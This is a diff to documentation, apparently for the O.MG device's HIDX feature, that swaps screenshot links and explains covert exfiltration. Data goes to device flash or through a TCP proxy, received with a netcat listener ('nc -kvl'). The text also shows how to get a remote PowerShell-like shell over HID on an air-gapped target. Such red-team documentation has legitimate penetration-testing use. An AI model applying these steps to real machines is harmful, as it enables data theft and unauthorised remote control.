@@ -36,14 +36,14 @@ To configure HIDX - Covert Exfil, you have to browse your OMG devices web interf
 
 Then navigate to the SETTINGS' NET tab, scroll down to the bottom and enable "HIDX file".
 
-![HIDX file](https://imgur.com/yFMcAmm.png)
+![HIDX file](https://imgur.com/cM7S9Qp.png)
 
-Exfiltrated data will now be saved onto the OMG devices flash storage.
+Exfiltrated data will now be saved onto the OMG devices flash storage and can be retreived via the [Download HIDX File] button.
 
 ### HIDX proxy Exfil
 - If you want to use the OMG device as a proxy for exfiltrated data, open up [SETTINGS] and navigate to the bottom of the [NET] tab. Configure HIDX with an IP-address and port the OMG device can connect to and start "HIDX TCP" by toggleing the switch. For the best experience, you may want to enable HIDX on boot aswell.
 
-![HIDX menu](https://imgur.com/5Tqep7T.png)
+![HIDX menu](https://imgur.com/fxaRJqF.png)
 
 Afterwards, data can be received via the listening host. Any language or tool that supports a listening TCP socket can be used with the OMG device. The easiest example is utilizing nc (netcat) to create a persistent listener to receive the relayed data: ```nc -kvl 0.0.0.0 1234```
 
@@ -66,7 +66,7 @@ A bidirectional, powershell like connection can be achieved using the [`win-hids
 
 First of all you need to configure your HIDX settings. Open up [SETTINGS] and navigate to the bottom of the [NET] tab. Configure HIDX with an IP-address and port the OMG device can connect to and start "HIDX TCP" by toggleing the switch. For the best experience, you may want to enable HIDX on boot aswell.
 
-![HIDX menu](https://imgur.com/5Tqep7T.png)
+![HIDX menu](https://imgur.com/fxaRJqF.png)
 
 #### Creating the Destination Listener  ####
 
@@ -74,7 +74,7 @@ Any language or tool that supports a listening TCP socket can be used with the O
 
 Afterwards you can start the python listener on your receiving host with the port you defined above. This will create a network connection between your host and the OMG Elite device: `python3 universal-hidxcli.py <host> <port>`
 
-![Py listener](https://imgur.com/dO3yoSs.png)
+![Py listener](https://imgur.com/MAuYxAn.png)
 
 #### Identifying the endpoint ####
 
@@ -89,7 +89,7 @@ The system should now be ready to receive commands.
 
 If everything went successful, Powershell commands and syntax can now be used to interact with the system remotely.
 
-![Py execution](https://imgur.com/nt3UCTA.png)
+![Py execution](https://imgur.com/WLg9WvA.png)
 
 _Keep in mind: A network connection is only established between your host and the OMG device. The target system does not need any network connection at all._
 
